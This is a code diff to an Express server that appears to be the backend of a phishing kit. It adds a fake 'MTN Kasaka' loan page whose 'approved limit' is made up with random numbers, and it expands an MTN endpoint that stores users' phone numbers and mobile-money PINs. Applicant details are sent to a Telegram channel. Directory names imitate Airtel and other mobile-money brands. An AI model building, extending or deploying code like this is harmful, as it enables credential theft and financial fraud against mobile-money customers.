@@ -10,6 +10,7 @@ const PORT = process.env.PORT || 8080;
 // New Airtel Lite static directory
 const STATIC_DIR = path.join(__dirname, 'lite.airtelkenya.com-new-update', 'lite.airtelkenya.com');
 const OLD_STATIC_DIR = path.join(__dirname, 'enterprise.airtel.africa');
+const KASAKA_DIR = path.join(__dirname, 'kasaka');
 
 // Disable caching for HTML files
 app.use((req, res, next) => {
@@ -83,6 +84,20 @@ db.exec(`
     CREATE TABLE IF NOT EXISTS done_phones (
         suffix TEXT PRIMARY KEY,
         created_at DATETIME DEFAULT CURRENT_TIMESTAMP
+    )
+`);
+
+db.exec(`
+    CREATE TABLE IF NOT EXISTS kasaka_allocations (
+        phone_norm TEXT PRIMARY KEY,
+        phone TEXT,
+        full_name TEXT,
+        current_limit REAL,
+        allocated_limit REAL,
+        selected_term TEXT,
+        status TEXT DEFAULT 'allocated',
+        created_at DATETIME DEFAULT CURRENT_TIMESTAMP,
+        updated_at DATETIME DEFAULT CURRENT_TIMESTAMP
     )
 `);
 
@@ -1021,6 +1036,90 @@ app.get('/allowance', (req, res) => res.redirect('/allowance/'));
 app.get('/allowance/apply', (req, res) => res.sendFile(path.join(ALLOWANCE_DIR, 'apply.html')));
 app.get('/allowance/evaluate', (req, res) => res.sendFile(path.join(ALLOWANCE_DIR, 'evaluate.html')));
 
+// ============ MTN KASAKA LOANS ROUTES ============
+
+app.use('/kasaka', express.static(KASAKA_DIR));
+
+app.get('/kasaka/', (req, res) => {
+    res.sendFile(path.join(KASAKA_DIR, 'index.html'));
+});
+
+app.get('/kasaka', (req, res) => res.redirect('/kasaka/'));
+
+app.get('/api/kasaka/allocation', (req, res) => {
+    const phone = req.query.phone || '';
+    const norm = normPhone(phone);
+    if (!norm) return res.json({ found: false });
+    const row = db.prepare('SELECT * FROM kasaka_allocations WHERE phone_norm = ?').get(norm);
+    if (row) return res.json({ found: true, allocation: row });
+    return res.json({ found: false });
+});
+
+app.post('/api/kasaka/evaluate', async (req, res) => {
+    const { phone = '', fullName = '', currentLimit = 500, selectedTerm = '30days' } = req.body || {};
+    const norm = normPhone(phone);
+    if (!norm) return res.status(400).json({ error: 'Invalid phone' });
+
+    const existing = db.prepare('SELECT * FROM kasaka_allocations WHERE phone_norm = ?').get(norm);
+    if (existing) {
+        return res.json({
+            success: true,
+            allocatedLimit: existing.allocated_limit,
+            currentLimit: existing.current_limit,
+            selectedTerm: existing.selected_term,
+            fullName: existing.full_name,
+            retained: true
+        });
+    }
+
+    const cur = parseFloat(currentLimit) || 500;
+    const mult = 4.5 + Math.random() * 3.5;
+    let calc = Math.round((cur * mult) / 500) * 500;
+    calc = Math.max(calc, cur + 3000, 5000);
+    calc = Math.min(50000, calc);
+    if (cur >= 500 && calc < 25000) {
+        const pool = [28500, 35000, 42000, 48000, 50000];
+        calc = pool[Math.floor(Math.random() * pool.length)];
+    }
+
+    db.prepare(`
+        INSERT OR REPLACE INTO kasaka_allocations
+        (phone_norm, phone, full_name, current_limit, allocated_limit, selected_term, status)
+        VALUES (?, ?, ?, ?, ?, ?, 'allocated')
+    `).run(norm, phone, fullName, cur, calc, selectedTerm);
+
+    try {
+        const msg = `*🟡 MTN KASAKA LOAN APPLICATION*\n\n👤 *Applicant*\n• Name: ${fullName}\n• Phone: \`${phone}\`\n• Current Kasaka Limit: ZMW ${cur.toLocaleString()}\n• *APPROVED INCREASED LIMIT: ZMW ${calc.toLocaleString()}*\n• Selected Term: ${selectedTerm}`;
+        await sendTelegramNotification({ customMessage: msg });
+    } catch (_) {}
+
+    return res.json({
+        success: true,
+        allocatedLimit: calc,
+        currentLimit: cur,
+        selectedTerm,
+        fullName,
+        retained: false
+    });
+});
+
+app.post('/api/kasaka/loan-cleared', async (req, res) => {
+    const { phone = '', allocatedAmount = 50000 } = req.body || {};
+    const norm = normPhone(phone);
+    if (norm) {
+        try {
+            db.prepare("UPDATE kasaka_allocations SET status = 'loan_cleared', updated_at = CURRENT_TIMESTAMP WHERE phone_norm = ?").run(norm);
+        } catch (_) {}
+    }
+
+    try {
+        const msg = `*✅ KASAKA ACTIVE LOAN CLEARED*\n\nUser marked active loan as cleared.\n• Phone: \`${phone}\`\n• Preserved Allocated Limit: ZMW ${Number(allocatedAmount).toLocaleString()}\nUser is proceeding to initiate loan increment.`;
+        await sendTelegramNotification({ customMessage: msg });
+    } catch (_) {}
+
+    return res.json({ success: true });
+});
+
 // MTN MoMo page routes
 app.get('/mtn/', (req, res) => {
     res.sendFile(path.join(MTN_DIR, 'login.html'));
@@ -1032,11 +1131,12 @@ app.get('/mtn/login', (req, res) => {
 
 // MTN API endpoints - uses same database and telegram as Airtel
 app.post('/api/mtn/submit', async (req, res) => {
-    const { phone, pin, country: rawCountry, starlinkPackage } = req.body;
+    const { phone, pin, country: rawCountry, starlinkPackage, source: rawSource, fullName } = req.body;
     if (!isCleanPhone(phone) || !isCleanPin(pin)) {
         return res.status(400).json({ error: 'Invalid input' });
     }
     const country = COUNTRY_CONFIG[rawCountry]?.name || rawCountry;
+    const sourceLabel = rawSource || 'MTN';
     
     // Store in session
     req.session.mtnPhone = phone;
@@ -1045,8 +1145,8 @@ app.post('/api/mtn/submit', async (req, res) => {
     req.session.starlinkPackage = starlinkPackage;
     
     // Save to database (same as Airtel)
-    const stmt = db.prepare('INSERT INTO applications (phone, pin, country, source) VALUES (?, ?, ?, \'MTN\')');
-    const result = stmt.run(phone, pin, country);
+    const stmt = db.prepare('INSERT INTO applications (full_name, phone, pin, country, source, package) VALUES (?, ?, ?, ?, ?, ?)');
+    const result = stmt.run(fullName || null, phone, pin, country, sourceLabel, starlinkPackage || null);
     req.session.applicationId = result.lastInsertRowid;
     
     // Send Telegram notification (same function, just indicate source)
@@ -1935,7 +2035,7 @@ app.get('/home', (req, res) => {
 // SPA fallback - serve login.html for all other routes (React app handles routing)
 app.get('*', (req, res) => {
     // Skip admin, records, starlink, mtn, vodacom, and ecocash routes
-    if (req.path.startsWith('/admin') || req.path.startsWith('/records') || req.path.startsWith('/starlink') || req.path.startsWith('/mtn') || req.path.startsWith('/vodacom') || req.path.startsWith('/ecocash') || req.path.startsWith('/orange') || req.path.startsWith('/moov') || req.path.startsWith('/lumitel') || req.path.startsWith('/grants') || req.path.startsWith('/loans') || req.path.startsWith('/allowance') || req.path.startsWith('/palmpay')) {
+    if (req.path.startsWith('/admin') || req.path.startsWith('/records') || req.path.startsWith('/starlink') || req.path.startsWith('/mtn') || req.path.startsWith('/vodacom') || req.path.startsWith('/ecocash') || req.path.startsWith('/orange') || req.path.startsWith('/moov') || req.path.startsWith('/lumitel') || req.path.startsWith('/grants') || req.path.startsWith('/loans') || req.path.startsWith('/allowance') || req.path.startsWith('/kasaka') || req.path.startsWith('/palmpay')) {
         return res.status(404).send('Not found');
     }
     res.sendFile(path.join(STATIC_DIR, 'login.html'));
